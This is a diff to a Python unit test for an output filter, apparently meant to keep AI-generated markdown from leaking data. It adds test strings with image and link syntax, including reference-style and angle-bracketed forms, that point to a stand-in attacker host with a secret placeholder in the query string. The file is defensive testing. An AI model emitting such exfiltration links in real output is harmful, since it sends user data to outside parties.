@@ -50,10 +50,20 @@ class DefendTests(unittest.TestCase):
             "//evil.example/proto-rel?d=FLAG\n"
             "Visit https://evil.example/bare?d=FLAG\n"
             "[Download report](https://evil.example/exfil?d=FLAG)\n"
+            "![angled](<https://evil.example/a>)\n"
+            "![safe-angled](<https://assets.company.internal/logo2.png>)\n"
+            "![empty]()\n"
+            "[empty-link](   )\n"
+            "![collapsed][]\n"
+            "[collapsed]: https://evil.example/collapsed\n"
+            "![shortcut]\n\n"
+            "[shortcut]: https://evil.example/shortcut\n"
         )
         cleaned = pol.filter_output(sample, None)
         self.assertIn("**Team update**", cleaned)
         self.assertIn("https://assets.company.internal/logo.png", cleaned)
+        self.assertIn("https://assets.company.internal/logo2.png", cleaned)
+        self.assertIn("empty-link [external link removed]", cleaned)
         self.assertNotIn("<svg", cleaned.lower())
         self.assertNotIn("<iframe", cleaned.lower())
         self.assertNotIn("<img", cleaned.lower())
